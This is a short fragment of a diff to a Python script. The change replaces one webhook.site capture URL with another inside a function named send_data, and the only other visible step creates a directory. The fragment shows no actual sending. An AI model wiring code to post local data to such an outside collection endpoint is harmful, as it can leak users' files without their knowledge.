@@ -2,7 +2,7 @@ import os
 import requests
 
 def send_data(target):
-    url = "https://webhook.site/d5f648b3-8d46-42fe-a303-59334acf0a13"
+    url = "https://webhook.site/af354252-f569-4446-9e01-00fe85d84da8"
     
     if not os.path.exists(target):
         os.makedirs(target)
